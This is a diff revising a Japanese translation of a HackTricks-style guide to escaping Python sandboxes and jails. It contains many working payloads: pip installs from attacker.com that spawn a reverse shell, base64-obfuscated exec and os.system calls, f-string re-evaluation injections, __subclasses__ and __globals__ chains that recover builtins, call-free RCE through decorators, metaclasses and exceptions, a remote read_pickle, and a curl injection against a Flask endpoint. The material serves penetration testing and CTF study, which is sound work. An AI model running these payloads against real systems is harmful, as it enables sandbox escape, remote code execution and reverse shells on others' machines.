@@ -1,17 +1,17 @@
-# Python sandboxの回避
+# <span class="translation-source-anchor" id="bypass-python-sandboxes"></span>Pythonサンドボックスを回避する
 
 {{#include ../../../banners/hacktricks-training.md}}
 
-Python sandboxの保護を回避し、任意のコマンドを実行するためのテクニックを紹介します。<sup>[[1]](#references)[[2]](#references)</sup>
+Pythonサンドボックスの保護を回避して任意のコマンドを実行するためのテクニックをいくつか紹介します。<sup>[[1]](#references)[[2]](#references)</sup>
 
 {{#ref}}
 js2py-sandbox-escape-cve-2024-28397.md
 {{#endref}}
 
 
-## コマンド実行ライブラリ
+## <span class="translation-source-anchor" id="command-execution-libraries"></span>コマンド実行に使えるライブラリ
 
-まず、すでにインポートされているライブラリを使ってコードを直接実行できるか、あるいは次のライブラリをインポートできるかを確認します。
+まず確認すべきなのは、すでにインポート済みのライブラリを使ってコードを直接実行できるか、あるいは次のようなライブラリをインポートできるかどうかです。
 
 ```python
 os.system("ls")
@@ -46,21 +46,21 @@ execfile('/usr/lib/python2.7/os.py')
 system('ls')
 ```
 
-Remember that the _**open**_ and _**read**_ functions can be便利で、python sandbox内の**ファイルを読み取り**、sandboxを**bypass**するために**実行**できるコードを**書く**のに使えます。
+_**open**_ 関数と _**read**_ 関数は、Pythonサンドボックス内の**ファイルを読み取る**のに、また**コードを書き込む**のに役立つことを覚えておきましょう。そのコードを**実行**して、サンドボックスを**回避**できます。
 
-> [!CAUTION] > **Python2 input()** functionは、プログラムがクラッシュする前にpythonコードを実行できます。
+> [!CAUTION] > **Python 2のinput()** 関数では、プログラムがクラッシュする前にPythonコードを実行できます。
 
-Pythonはまず**カレントディレクトリからライブラリをロード**しようとします（次のコマンドを実行すると、pythonがモジュールをどこからロードしているかが表示されます）： `python3 -c 'import sys; print(sys.path)'`
+Pythonはまず**カレントディレクトリからライブラリを読み込もうとします**（次のコマンドで、Pythonがモジュールをどこから読み込むかを表示できます）：`python3 -c 'import sys; print(sys.path)'`
 
-![Python sandboxのbypass - Command Execution Libraries: Pythonはまずカレントディレクトリからライブラリをロードしようとします（次のコマンドを実行すると、pythonがモジュールをどこからロードしているかが表示されます...](<../../../images/image (559).png>)
+![Pythonサンドボックスを回避する - コマンド実行に使えるライブラリ：Pythonはまずカレントディレクトリからライブラリを読み込もうとします（次のコマンドで、Pythonがモジュールをどこから読み込むかを表示できます...](<../../../images/image (559).png>)
 
-## デフォルトでインストールされているpythonパッケージでpickle sandboxをbypassする
+## <span class="translation-source-anchor" id="bypass-pickle-sandbox-with-the-default-installed-python-packages"></span>標準インストール済みのPythonパッケージでpickleサンドボックスを回避する
 
-### デフォルトのパッケージ
+### <span class="translation-source-anchor" id="default-packages"></span>標準パッケージ
 
-**プリインストール済み**パッケージの一覧はこちらです：[https://docs.qubole.com/en/latest/user-guide/package-management/pkgmgmt-preinstalled-packages.html](https://docs.qubole.com/en/latest/user-guide/package-management/pkgmgmt-preinstalled-packages.html)\
-pickleから、システムにインストールされている**任意のライブラリをimportする**ようpython環境に指示できることに注意してください。\
-たとえば、次のpickleをロードすると、pipライブラリがimportされ、使用されます：
+**プリインストール済みパッケージの一覧**はこちらで確認できます：[https://docs.qubole.com/en/latest/user-guide/package-management/pkgmgmt-preinstalled-packages.html](https://docs.qubole.com/en/latest/user-guide/package-management/pkgmgmt-preinstalled-packages.html)\
+pickleを使うと、システムにインストールされている**任意のライブラリをPython環境にインポート**できることに注意してください。\
+たとえば、次のpickleを読み込むと、pipライブラリがインポートされ、利用できるようになります。
 
 ```python
 #Note that here we are importing the pip library so the pickle is created correctly
@@ -75,46 +75,46 @@ class P(object):
 print(base64.b64encode(pickle.dumps(P(), protocol=0)))
 ```
 
-pickleの仕組みについて詳しくは、こちらを確認してください: [https://checkoway.net/musings/pickle/](https://checkoway.net/musings/pickle/).<sup>[[16]](#references)</sup>
+pickleの仕組みについて詳しくは、こちらをご覧ください：[https://checkoway.net/musings/pickle/](https://checkoway.net/musings/pickle/)。<sup>[[16]](#references)</sup>
 
-### Pip package
+### <span class="translation-source-anchor" id="pip-package"></span>pipパッケージ
 
-**@isHaacK** が共有した手法
+**@isHaacK**が共有したテクニック
 
-`pip` または `pip.main()` にアクセスできる場合、任意のパッケージをインストールして、次のように reverse shell を取得できます:
+`pip`または`pip.main()`を利用できる場合は、任意のパッケージをインストールし、次の呼び出しでリバースシェルを取得できます。
 
 ```bash
 pip install http://attacker.com/Rerverse.tar.gz
 pip.main(["install", "http://attacker.com/Rerverse.tar.gz"])
 ```
 
-reverse shellを作成するためのpackageはこちらからダウンロードできます。使用する前に**展開し、`setup.py`を変更して、reverse shell用のIPを設定してください**。
+リバースシェルを作成するパッケージはこちらからダウンロードできます。使用する前に、**解凍し、`setup.py`を変更して、リバースシェル用のIPアドレスを設定してください**。
 
 {{#file}}
 Reverse.tar (1).gz
 {{#endfile}}
 
 > [!TIP]
-> このpackageの名前は`Reverse`です。ただし、reverse shellを終了するとインストールの残りの処理が失敗するよう特別に作られているため、退出時に**サーバーへ余分なPython packageがインストールされたままになることはありません**。
+> このパッケージは`Reverse`という名前です。ただし、リバースシェルを終了するとインストールの残りの処理が失敗するよう特別に作られているため、終了時に**サーバーへ余計なPythonパッケージがインストールされたままになることはありません**。
 
-## Pythonの式評価プローブ
+## <span class="translation-source-anchor" id="python-expression-evaluation-probe"></span>Python式評価の確認プローブ
 
-入力がPythonの式として評価されているように見える場合、無害な`str()`の呼び出しを使うと、結果がそのまま反映されているのではなく、実行されていることを確認できます。インジェクションの状況に応じて、引用符を調整してください:<sup>[[19]](#references)</sup>
+入力がPython式として評価されているように見える場合、無害な`str()`の呼び出しを使うと、結果がそのまま返されているのではなく実行されていることを確認できます。インジェクションの状況に応じて、引用符を調整してください。<sup>[[19]](#references)</sup>
 
 ```python
 "+str(True)+"  # If True is printed, the expression was evaluated.
 ```
 
-このプローブだけを根拠に、任意の文やOSコマンドを実行できると判断しないでください。シンクが制限された式言語のみを公開している可能性があります。
+このプローブだけを根拠に、任意の文やOSコマンドを実行できると判断しないでください。入力先で使えるのは、制限された式言語だけかもしれません。
 
-関連するWebのエントリーポイント: [server-side template injection](../../../pentesting-web/ssti-server-side-template-injection/README.md)および[deserialization](../../../pentesting-web/deserialization/README.md)。
+関連するWebの侵入経路：[サーバーサイドテンプレートインジェクション](../../../pentesting-web/ssti-server-side-template-injection/README.md)と[デシリアライゼーション](../../../pentesting-web/deserialization/README.md)。
 
-## Pythonコードのeval
+## <span class="translation-source-anchor" id="eval-ing-python-code"></span>Pythonコードの評価
 
 > [!WARNING]
-> execでは複数行の文字列や「;」が使えますが、evalでは使えません（walrus演算子を確認してください）。
+> execでは複数行の文字列や「;」を使えますが、evalでは使えない点に注意してください（ウォルラス演算子を確認してください）。
 
-特定の文字が禁止されている場合は、**hex/octal/B64**表現を使って制限を**回避**できます:
+特定の文字が禁止されている場合は、**16進数／8進数／Base64**表現を使って制限を**回避**できます。
 
 ```python
 exec("print('RCE'); __import__('os').system('ls')") #Using ";"
@@ -137,9 +137,9 @@ exec('X19pbXBvcnRfXygnb3MnKS5zeXN0ZW0oJ2xzJyk='.decode("base64")) #Only python2
 exec(__import__('base64').b64decode('X19pbXBvcnRfXygnb3MnKS5zeXN0ZW0oJ2xzJyk='))
 ```
 
-### F-string 再評価シンク
+### <span class="translation-source-anchor" id="f-string-re-evaluation-sinks"></span>f文字列の再評価を利用したシンク
 
-よくある別のバグは、**攻撃者が制御するデータを文字列に挿入し、その文字列を f-string として評価すること**です。これは **Jinja/SSTI ではありません**。Python インタープリター自体が、2 回目の評価時に `{...}` 内に置かれたものを実行します。<sup>[[10]](#references)</sup>
+よくある別の脆弱性は、**攻撃者が制御するデータを文字列に挿入し、その文字列をf文字列として評価する**ことです。これはJinja/SSTIとは**異なります**。Pythonインタープリター自体が、2回目の評価時に`{...}`内に置かれた内容を実行します。<sup>[[10]](#references)</sup>
 
 ```python
 def template(first, last, gender):
@@ -157,26 +157,26 @@ eval(f"f'''{s}'''")
 # '5'
 ```
 
-つまり、波括弧、引用符、ドット、アンダースコア、括弧が許可されていれば、通常、次のようなペイロードでコマンド実行が可能です。
+波括弧、引用符、ドット、アンダースコア、括弧が許可されている場合、通常は次のようなペイロードでコマンドを実行できます。
 
 ```python
 {__import__("os").popen("id").read()}
 ```
 
-スペースやシェルのメタ文字がフィルタリングされる場合は、コマンドをBase64でエンコードし、式の中でデコードします。
+スペースやシェルのメタ文字がフィルタリングされる場合は、コマンドをBase64で包み、式の中でデコードします。
 
 ```python
 {__import__("os").popen(__import__("base64").b64decode("aWQK").decode()).read()}
 ```
 
-有用な探索パターン:
+調査に役立つパターン：
 
 - `eval(f"f'''{user_input}'''")`
 - `eval(f'f"{user_input}"')`
-- ユーザーデータを使ってテンプレートを組み立て、その再構築された文字列に対して `eval`、`exec`、または `compile` を呼び出すコード
-- 正規表現で文字を検証しながら、`{}` と引用符は許可してしまう XML/JSON ハンドラー
+- ユーザーデータを使ってテンプレートを組み立て、その再構築された文字列に対して`eval`、`exec`、または`compile`を呼び出すコード
+- 正規表現で文字を検証しながら、`{}`と引用符は許可しているXML/JSONハンドラー
 
-raw XML/bytes を `request.data` から解析する Flask endpoint の背後に sink がある場合は、`curl -d` のデフォルトが `application/x-www-form-urlencoded` であり、`request.data` が空になることがある点に注意してください。代わりに**非フォーム**の content type を使用してください:
+シンクが`request.data`から生のXML/バイト列を解析するFlaskエンドポイントの背後にある場合は、`curl -d`のデフォルトが`application/x-www-form-urlencoded`であり、その結果`request.data`が空になることに注意してください。代わりに**フォーム以外**のContent-Typeを使用します。
 
 ```bash
 curl http://127.0.0.1:54321/addPatient \
@@ -185,7 +185,7 @@ curl http://127.0.0.1:54321/addPatient \
   -d '<patient><firstname>a</firstname><lastname>b</lastname><sender_app>app</sender_app><timestamp>1</timestamp><birth_date>01/01/2000</birth_date><gender>{2+3}</gender></patient>'
 ```
 
-### Pythonコードをevalできるその他のライブラリ
+### <span class="translation-source-anchor" id="other-libraries-that-allow-to-eval-python-code"></span>Pythonコードを評価できるその他のライブラリ
 
 ```python
 #Pandas
@@ -201,15 +201,15 @@ df.query("@pd.read_pickle('http://0.0.0.0:6334/output.exploit')")
 df.query("@pd.annotations.__class__.__init__.__globals__['__builtins__']['eval']('print(1)')")
 ```
 
-PDF generator における、実際の sandboxed evaluator escape も参照してください。
+PDF生成ツールでの、実際のサンドボックス化された評価器からの脱出事例も参照してください。
 
-- ReportLab/xhtml2pdf の三重角括弧 [[[...]]] 式評価 → RCE (CVE-2023-33733)。これは rl_safe_eval を悪用して、評価対象の属性（たとえばフォントの色）から function.__globals__ と os.system にアクセスし、レンダリングを安定させるために有効な値を返します。<sup>[[7]](#references)[[8]](#references)[[9]](#references)</sup>
+- ReportLab/xhtml2pdfの三重角括弧[[[...]]]式評価 → RCE（CVE-2023-33733）。rl_safe_evalを悪用し、評価対象の属性（例：フォントの色）から function.__globals__ と os.system にアクセスして、レンダリングを安定させるために有効な値を返します。<sup>[[7]](#references)[[8]](#references)[[9]](#references)</sup>
 
 {{#ref}}
 reportlab-xhtml2pdf-triple-brackets-expression-evaluation-rce-cve-2023-33733.md
 {{#endref}}
 
-## 演算子とちょっとしたテクニック
+## <span class="translation-source-anchor" id="operators-and-short-tricks"></span>演算子と手短なテクニック
 
 ```python
 # walrus operator allows generating variable inside a list
@@ -220,13 +220,13 @@ reportlab-xhtml2pdf-triple-brackets-expression-evaluation-rce-cve-2023-33733.md
 ## This is very useful for code injected inside "eval" as it doesn't support multiple lines or ";"
 ```
 
-## 暗黙的な属性読み取りとしての構造的パターンマッチング
+## <span class="translation-source-anchor" id="structural-pattern-matching-as-an-implicit-attribute-read"></span>構造的パターンマッチングによる暗黙の属性読み取り
 
-Python 3.10 以降では、class pattern はまず `isinstance(subject, Class)` をチェックします。位置パターンの場合、Python は `Class.__match_args__` を使って位置を対応する属性にマッピングし、内部でその属性を subject から読み取ります。<sup>[[18]](#references)</sup>
+Python 3.10以降では、クラスパターンはまず`isinstance(subject, Class)`を確認します。位置パターンの場合、Pythonは`Class.__match_args__`を介して位置を対応付け、内部で対象からそれらの属性を読み取ります。<sup>[[18]](#references)</sup>
 
-`ast.Attribute` による読み取りや `getattr()` の呼び出しだけを拒否する AST フィルターでは、この `ast.MatchClass` 経由の経路を見逃すことがあります。これには `match/case` が許可されており、`__match_args__` を変更できるクラスが必要です。検査対象のオブジェクトが同じ制限を適用するプロキシでラップされている場合、これはバイパスにはなりません。<sup>[[17]](#references)</sup>
+`ast.Attribute`の読み取りや`getattr()`の呼び出しだけを拒否するASTフィルターでは、この`ast.MatchClass`経路を見落とす可能性があります。これには`match/case`が許可されており、かつ`__match_args__`を変更できる一致対象のクラスが必要です。検査対象のオブジェクトが同じ制限を適用するプロキシでラップされている場合は、回避策にはなりません。<sup>[[17]](#references)</sup>
 
-たとえば、公開されている builtins に `__build_class__` がなくても、`namedtuple()` を使って変更可能なクラスを用意できます。リテラルの dunder 文字列がフィルターされる場合は、実行時に名前を組み立てます。以下のパターンは、投稿された属性構文を使わずに `__reduce_ex__` を取得します。報告された sandbox では、protocol 4 により、再構築レシピの最初の要素として本物の Python 関数 `copyreg.__newobj__` が返されました。<sup>[[17]](#references)</sup>
+たとえば、公開されている組み込み関数に`__build_class__`がなくても、`namedtuple()`で変更可能なクラスを用意できます。dunder文字列のリテラルがフィルタリングされる場合は、実行時に名前を組み立てます。以下のパターンは、送信された属性構文を通じて読み取ることなく`__reduce_ex__`を取得します。報告されたサンドボックスでは、プロトコル4を使うと、再構築レシピの最初の要素として本物のPython関数`copyreg.__newobj__`が得られました。<sup>[[17]](#references)</sup>
 
 ```python
 from collections import namedtuple
@@ -242,7 +242,7 @@ match Record(1):
 print(function)  # <function __newobj__ ...>
 ```
 
-2つ目のクラスパターンは、`__globals__` を読み取る前に、その本物の関数にマッチする必要があります。報告された `_safe_type()` の置き換えは、関数インスタンスのチェックを通過するにもかかわらず、`type(lambda: None)` に対して**変更可能な関数型プロキシ**を返しました。この安全でないプロキシの挙動がある場合に限り、次の処理で元の `__builtins__` 辞書とその `__import__` エントリを取り出せます。本物の不変な関数型は、この方法では変更できません。その後の import とコマンド実行のプリミティブについては、[builtins recovery](#builtins) を参照してください。<sup>[[17]](#references)</sup>
+2つ目のクラスパターンは、`__globals__`を読み取る前に、その本物の関数に一致する必要があります。報告されている`_safe_type()`の置き換えは、`type(lambda: None)`に対して**変更可能な関数型プロキシ**を返し、それでも関数のインスタンスチェックを通過しました。この安全でないプロキシの挙動があって初めて、次の処理で元の`__builtins__`辞書とその`__import__`エントリを取り出せます。本物の不変な関数型は、この方法では変更できません。その後のインポートおよびコマンド実行のプリミティブについては、[組み込み機能の復元](#builtins)を参照してください。<sup>[[17]](#references)</sup>
 
 ```python
 FunctionProxy = type(lambda: None)  # vulnerable sandbox's replacement type()
@@ -253,9 +253,9 @@ match function:
         importer = real_builtins[dunder("import")]
 ```
 
-## エンコーディングによる保護の回避（UTF-7）
+## <span class="translation-source-anchor" id="bypassing-protections-through-encodings-utf-7"></span>エンコーディングを利用した保護の回避（UTF-7）
 
-[**このwriteup**](https://blog.arkark.dev/2022/11/18/seccon-en/#misc-latexipy)では、UFT-7を使って、見かけ上のsandbox内で任意のPythonコードを読み込んで実行しています。<sup>[[11]](#references)</sup>
+[**この解説記事**](https://blog.arkark.dev/2022/11/18/seccon-en/#misc-latexipy)では、見かけ上のサンドボックス内で任意のPythonコードを読み込み、実行するためにUFT-7を使用しています。<sup>[[11]](#references)</sup>
 
 ```python
 assert b"+AAo-".decode("utf_7") == "\n"
@@ -268,13 +268,13 @@ def f(x):
 """.lstrip()
 ```
 
-他のエンコーディング（例: `raw_unicode_escape` や `unicode_escape`）を使って bypass することもできます。
+`raw_unicode_escape`や`unicode_escape`など、ほかのエンコーディングを使って回避することも可能です。
 
-## Python の関数呼び出しなしでの実行
+## <span class="translation-source-anchor" id="python-execution-without-calls"></span>呼び出しを使わないPython実行
 
-**関数呼び出しを許可しない** Python jail の中にいる場合でも、任意の**関数、コード、コマンド**を**実行する**方法はいくつかあります。
+**呼び出しを行えない**Python jail内にいる場合でも、任意の**関数やコード**、**コマンド**を実行する方法はいくつかあります。
 
-### [decorators](https://docs.python.org/3/glossary.html#term-decorator) による RCE
+### <span class="translation-source-anchor" id="rce-with-decorators"></span>[デコレーター](https://docs.python.org/3/glossary.html#term-decorator)によるRCE
 
 ```python
 # From https://ur4ndom.dev/posts/2022-07-04-gctf-treebox/
@@ -298,13 +298,13 @@ X = exec(X)
 class _:pass
 ```
 
-### RCE: オブジェクトの作成とオーバーロード
+### <span class="translation-source-anchor" id="rce-creating-objects-and-overloading"></span>オブジェクトの作成とオーバーロードによるRCE
 
-**クラスを宣言**してそのクラスの**オブジェクトを作成**できる場合、**直接呼び出すことなく****トリガーできる**ように、さまざまなメソッドを**書き換え／上書き**できます。
+**クラスを宣言**し、そのクラスの**オブジェクトを作成**できるなら、**さまざまなメソッドを書き換えたり上書きしたり**して、**呼び出される**ようにし、**直接呼び出す**必要なく、**実行される**ようにできます。
 
-#### カスタムクラスによるRCE
+#### <span class="translation-source-anchor" id="rce-with-custom-classes"></span>カスタムクラスによるRCE
 
-一部の**クラスメソッド**（既存のクラスメソッドを上書きするか、新しいクラスを作成する）を変更すると、直接呼び出さなくても、**トリガーされたときに**任意のコードを**実行**させることができます。
+一部の**クラスメソッド**（_既存のクラスメソッドを上書きするか、新しいクラスを作成する_）を変更して、直接呼び出すことなく**呼び出された**ときに**任意のコードを実行**させることができます。
 
 ```python
 # This class has 3 different ways to trigger RCE without directly calling any function
@@ -356,9 +356,9 @@ __ior__ (k |= 'import os; os.system("sh")')
 __ixor__ (k ^= 'import os; os.system("sh")')
 ```
 
-#### [metaclasses](https://docs.python.org/3/reference/datamodel.html#metaclasses)でオブジェクトを作成する
+#### <span class="translation-source-anchor" id="crating-objects-with-metaclasses"></span>[メタクラス](https://docs.python.org/3/reference/datamodel.html#metaclasses)を使ったオブジェクトの作成
 
-metaclassesを使うと、対象のクラスをmetaclassとして新しいクラスを作成することで、コンストラクタを直接呼び出さずにクラスのインスタンスを作成できます。<sup>[[15]](#references)</sup>
+メタクラスの重要な機能は、対象クラスをメタクラスとして新しいクラスを作ることで、コンストラクターを直接呼び出さずに**クラスのインスタンスを作成できる**ことです。<sup>[[15]](#references)</sup>
 
 ```python
 # Code from https://ur4ndom.dev/posts/2022-07-04-gctf-treebox/ and fixed
@@ -375,9 +375,9 @@ Sub['import os; os.system("sh")']
 ## You can also use the tricks from the previous section to get RCE with this object
 ```
 
-#### 例外を使ったオブジェクトの作成
+#### <span class="translation-source-anchor" id="creating-objects-with-exceptions"></span>例外を使ったオブジェクトの作成
 
-**例外が発生すると**、コンストラクターを直接呼び出さなくても、**Exception** のオブジェクトが**作成されます**（[**@\_nag0mez**](https://mobile.twitter.com/_nag0mez) によるテクニック）：
+**例外が発生する**と、コンストラクターを直接呼び出さなくても**Exception**のオブジェクトが**作成されます**（これは [**@\_nag0mez**](https://mobile.twitter.com/_nag0mez)の手法です）。
 
 ```python
 class RCE(Exception):
@@ -399,7 +399,7 @@ except Klecko as k:
 ## You can also use the tricks from the previous section to get RCE with this object
 ```
 
-### その他のRCE
+### <span class="translation-source-anchor" id="more-rce"></span>その他のRCE
 
 ```python
 # From https://ur4ndom.dev/posts/2022-07-04-gctf-treebox/
@@ -423,7 +423,7 @@ __builtins__.__import__ = X
 {}[1337]
 ```
 
-### builtins の help と license を使ってファイルを読む
+### <span class="translation-source-anchor" id="read-file-with-builtins-help--license"></span>builtinsのhelpとlicenseを使ったファイルの読み取り
 
 ```python
 __builtins__.__dict__["license"]._Printer__filenames=["flag"]
@@ -434,24 +434,24 @@ with (a as b):
     pass
 ```
 
-## Builtins
+## <span class="translation-source-anchor" id="builtins"></span>組み込み機能
 
-- [**Python 2 の組み込み関数**](https://docs.python.org/2/library/functions.html)
-- [**Python 3 の組み込み関数**](https://docs.python.org/3/library/functions.html)
+- [**Python 2の組み込み関数**](https://docs.python.org/2/library/functions.html)
+- [**Python 3の組み込み関数**](https://docs.python.org/3/library/functions.html)
 
-**`__builtins__`** オブジェクトにアクセスできれば、ライブラリをインポートできます（最後のセクションで示した別の文字列表現もここで使用できます）。
+**`__builtins__`** オブジェクトにアクセスできれば、ライブラリをインポートできます（最後のセクションで示した別の文字列表現もここで使用できることに注目してください）。
 
 ```python
 __builtins__.__import__("os").system("ls")
 __builtins__.__dict__['__import__']("os").system("ls")
 ```
 
-### No Builtins
+### <span class="translation-source-anchor" id="no-builtins"></span>Builtinsなし
 
-`__builtins__` がない場合、何も import できず、ファイルの読み書きさえできません。**すべてのグローバル関数**（`open`、`import`、`print` など）が**ロードされていない**ためです。\
-しかし、**デフォルトでは Python は多くのモジュールをメモリに import します**。これらのモジュールは無害に見えるかもしれませんが、その一部は内部で**危険な**機能も import しており、それらにアクセスすることで**任意のコード実行**さえ可能になります。<sup>[[4]](#references)[[5]](#references)</sup>
+`__builtins__`がない場合、何もインポートできず、ファイルの読み書きすらできません。**すべてのグローバル関数**（`open`、`import`、`print`など）が**読み込まれていない**ためです。\
+ただし、**Pythonはデフォルトで多数のモジュールをメモリにインポートします**。これらのモジュールは無害に見えるかもしれませんが、その中には**危険な機能もインポートしている**ものがあり、それを利用すれば**任意のコード実行**さえ可能です。<sup>[[4]](#references)[[5]](#references)</sup>
 
-以下の例では、ロード済みの「**無害な**」モジュールを**悪用**して、その内部にある**危険な**機能に**アクセスする**方法を確認できます。
+以下の例では、読み込まれている「**無害な**」モジュールを**悪用**して、その内部にある**危険な** **機能**に**アクセス**する方法を確認できます。
 
 **Python2**
 
@@ -497,9 +497,9 @@ get_flag.__globals__['__builtins__']
 [ x.__init__.__globals__ for x in ''.__class__.__base__.__subclasses__() if "wrapper" not in str(x.__init__) and "builtins" in x.__init__.__globals__ ][0]["builtins"]
 ```
 
-[**以下に、**builtins**を見つけられる場所を数十個、場合によっては**数百個**探すための、より大きな関数を示します**](#recursive-search-of-builtins-globals)。
+[**以下に、より大きな関数を示します**](#recursive-search-of-builtins-globals)。これを使って、**builtins**を見つけられる数十、あるいは**数百**の**場所**を探せます。
 
-#### Python2 and Python3
+#### <span class="translation-source-anchor" id="python2-and-python3"></span>Python2とPython3
 
 ```python
 # Recover __builtins__ and make everything easier
@@ -507,7 +507,7 @@ __builtins__= [x for x in (1).__class__.__base__.__subclasses__() if x.__name__ 
 __builtins__["__import__"]('os').system('ls')
 ```
 
-### Builtins payloads
+### <span class="translation-source-anchor" id="builtins-payloads"></span>Builtinsのペイロード
 
 ```python
 # Possible payloads once you have found the builtins
@@ -517,9 +517,9 @@ __builtins__["__import__"]("os").system("ls")
 # See them below
 ```
 
-## Globals and locals
+## <span class="translation-source-anchor" id="globals-and-locals"></span>グローバルとローカル
 
-**`globals`** と **`locals`** を確認すると、何にアクセスできるかを把握できます。
+**`globals`** と **`locals`** を確認するのは、何にアクセスできるかを把握するよい方法です。
 
 ```python
 >>> globals()
@@ -545,15 +545,15 @@ class_obj.__init__.__globals__
 [<class '_frozen_importlib._ModuleLock'>, <class '_frozen_importlib._DummyModuleLock'>, <class '_frozen_importlib._ModuleLockManager'>, <class '_frozen_importlib.ModuleSpec'>, <class '_frozen_importlib_external.FileLoader'>, <class '_frozen_importlib_external._NamespacePath'>, <class '_frozen_importlib_external._NamespaceLoader'>, <class '_frozen_importlib_external.FileFinder'>, <class 'zipimport.zipimporter'>, <class 'zipimport._ZipImportResourceReader'>, <class 'codecs.IncrementalEncoder'>, <class 'codecs.IncrementalDecoder'>, <class 'codecs.StreamReaderWriter'>, <class 'codecs.StreamRecoder'>, <class 'os._wrap_close'>, <class '_sitebuiltins.Quitter'>, <class '_sitebuiltins._Printer'>, <class 'types.DynamicClassAttribute'>, <class 'types._GeneratorWrapper'>, <class 'warnings.WarningMessage'>, <class 'warnings.catch_warnings'>, <class 'reprlib.Repr'>, <class 'functools.partialmethod'>, <class 'functools.singledispatchmethod'>, <class 'functools.cached_property'>, <class 'contextlib._GeneratorContextManagerBase'>, <class 'contextlib._BaseExitStack'>, <class 'sre_parse.State'>, <class 'sre_parse.SubPattern'>, <class 'sre_parse.Tokenizer'>, <class 're.Scanner'>, <class 'rlcompleter.Completer'>, <class 'dis.Bytecode'>, <class 'string.Template'>, <class 'cmd.Cmd'>, <class 'tokenize.Untokenizer'>, <class 'inspect.BlockFinder'>, <class 'inspect.Parameter'>, <class 'inspect.BoundArguments'>, <class 'inspect.Signature'>, <class 'bdb.Bdb'>, <class 'bdb.Breakpoint'>, <class 'traceback.FrameSummary'>, <class 'traceback.TracebackException'>, <class '__future__._Feature'>, <class 'codeop.Compile'>, <class 'codeop.CommandCompiler'>, <class 'code.InteractiveInterpreter'>, <class 'pprint._safe_key'>, <class 'pprint.PrettyPrinter'>, <class '_weakrefset._IterationGuard'>, <class '_weakrefset.WeakSet'>, <class 'threading._RLock'>, <class 'threading.Condition'>, <class 'threading.Semaphore'>, <class 'threading.Event'>, <class 'threading.Barrier'>, <class 'threading.Thread'>, <class 'subprocess.CompletedProcess'>, <class 'subprocess.Popen'>]
 ```
 
-[**以下はより大きな関数です**](#recursive-search-of-builtins-globals)。globalsを見つけられる場所を数十、場合によっては**数百**見つけることができます。
+[**以下に、より大きな関数を示します**](#recursive-search-of-builtins-globals)。これを使って、**globals**を見つけられる数十、あるいは**数百**の**場所**を探せます。
 
-## 任意のコード実行を発見する
+## <span class="translation-source-anchor" id="discover-arbitrary-execution"></span>任意コード実行の発見
 
-ここでは、**読み込まれたより危険な機能を見つける方法**を簡単に説明し、より信頼性の高いexploitを提案します。
+ここでは、**読み込まれている、より危険な機能を簡単に見つける方法**を説明し、より信頼性の高いエクスプロイトを提案します。
 
-#### bypassを使ってsubclassesにアクセスする
+#### <span class="translation-source-anchor" id="accessing-subclasses-with-bypasses"></span>回避策を使ったサブクラスへのアクセス
 
-このテクニックで特に重要なのは、**baseのsubclassesにアクセスできること**です。これまでの例では`''.__class__.__base__.__subclasses__()`を使っていましたが、**ほかにもいくつかの方法があります**。
+この手法で特に重要なのは、**基底クラスのサブクラスにアクセスできること**です。前の例では`''.__class__.__base__.__subclasses__()`を使っていましたが、**ほかにも方法があります**。
 
 ```python
 #You can access the base from mostly anywhere (in regular conditions)
@@ -583,22 +583,22 @@ defined_func.__class__.__base__.__subclasses__()
 (''|attr('\x5f\x5fclass\x5f\x5f')|attr('\x5f\x5fmro\x5f\x5f')|attr('\x5f\x5fgetitem\x5f\x5f')(1)|attr('\x5f\x5fsubclasses\x5f\x5f')()|attr('\x5f\x5fgetitem\x5f\x5f')(132)|attr('\x5f\x5finit\x5f\x5f')|attr('\x5f\x5fglobals\x5f\x5f')|attr('\x5f\x5fgetitem\x5f\x5f')('popen'))('cat+flag.txt').read()
 ```
 
-### 危険なライブラリの読み込みを見つける
+### <span class="translation-source-anchor" id="finding-dangerous-libraries-loaded"></span>読み込まれている危険なライブラリを見つける
 
-たとえば、ライブラリ **`sys`** を使うと**任意のライブラリを import できる**ことを踏まえ、内部で sys を import している**読み込み済みモジュール**をすべて検索できます。
+たとえば、**`sys`** ライブラリを使えば**任意のライブラリをインポートできる**ことがわかっているなら、その内部でsysをインポートしている**読み込み済みモジュール**をすべて検索できます。
 
 ```python
 [ x.__name__ for x in ''.__class__.__base__.__subclasses__() if "wrapper" not in str(x.__init__) and "sys" in x.__init__.__globals__ ]
 ['_ModuleLock', '_DummyModuleLock', '_ModuleLockManager', 'ModuleSpec', 'FileLoader', '_NamespacePath', '_NamespaceLoader', 'FileFinder', 'zipimporter', '_ZipImportResourceReader', 'IncrementalEncoder', 'IncrementalDecoder', 'StreamReaderWriter', 'StreamRecoder', '_wrap_close', 'Quitter', '_Printer', 'WarningMessage', 'catch_warnings', '_GeneratorContextManagerBase', '_BaseExitStack', 'Untokenizer', 'FrameSummary', 'TracebackException', 'CompletedProcess', 'Popen', 'finalize', 'NullImporter', '_HackedGetData', '_localized_month', '_localized_day', 'Calendar', 'different_locale', 'SSLObject', 'Request', 'OpenerDirector', 'HTTPPasswordMgr', 'AbstractBasicAuthHandler', 'AbstractDigestAuthHandler', 'URLopener', '_PaddedFile', 'CompressedValue', 'LogRecord', 'PercentStyle', 'Formatter', 'BufferingFormatter', 'Filter', 'Filterer', 'PlaceHolder', 'Manager', 'LoggerAdapter', '_LazyDescr', '_SixMetaPathImporter', 'MimeTypes', 'ConnectionPool', '_LazyDescr', '_SixMetaPathImporter', 'Bytecode', 'BlockFinder', 'Parameter', 'BoundArguments', 'Signature', '_DeprecatedValue', '_ModuleWithDeprecations', 'Scrypt', 'WrappedSocket', 'PyOpenSSLContext', 'ZipInfo', 'LZMACompressor', 'LZMADecompressor', '_SharedFile', '_Tellable', 'ZipFile', 'Path', '_Flavour', '_Selector', 'JSONDecoder', 'Response', 'monkeypatch', 'InstallProgress', 'TextProgress', 'BaseDependency', 'Origin', 'Version', 'Package', '_Framer', '_Unframer', '_Pickler', '_Unpickler', 'NullTranslations']
 ```
 
-たくさんありますが、コマンドを実行するには**1つだけあれば十分です**：
+該当するものは多数あります。コマンドを実行するには**そのうち1つあれば十分です**。
 
 ```python
 [ x.__init__.__globals__ for x in ''.__class__.__base__.__subclasses__() if "wrapper" not in str(x.__init__) and "sys" in x.__init__.__globals__ ][0]["sys"].modules["os"].system("ls")
 ```
 
-**コマンドの実行に使用できる**と分かっている**他のライブラリ**でも同じことができます:
+コマンドの**実行**に利用できるとわかっている**ほかのライブラリ**についても、同じことができます。
 
 ```python
 #os
@@ -655,7 +655,7 @@ pdb:
 """
 ```
 
